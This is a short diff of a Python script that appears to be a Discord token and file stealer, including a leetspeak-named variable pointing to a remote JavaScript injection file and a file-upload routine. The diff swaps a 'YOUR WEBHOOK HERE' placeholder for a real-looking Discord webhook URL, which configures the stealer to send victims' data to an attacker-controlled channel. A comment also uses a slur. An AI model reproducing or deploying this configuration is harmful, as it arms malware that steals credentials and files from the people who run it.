@@ -207,7 +207,7 @@ def mac_check():
             pass
 
 
-hook = "YOUR WEBHOOK HERE"
+hook = "https://discord.com/api/webhooks/1413156967488163921/q8hTm4aE6KsKcN2OYbnsmB0PJck0VM4Ca1hEv-iufL6omflLFY-9wTJVrAbZQHZmJlp9"
 inj3c710n_url = "https://raw.githubusercontent.com/Ayhuuu/injection/main/index.js"
 # fun fact this injection bull shit is stolen from creal so imma use therre shit. blx devs are retarded
 color =  0x812118
@@ -1338,3 +1338,4 @@ if not DETECTED:
                 filetext += f"└─<:open_file_folder: [{fileanme}]({b})\n"
             filetext += "\n"
     UP104D("kiwi", filetext)
+
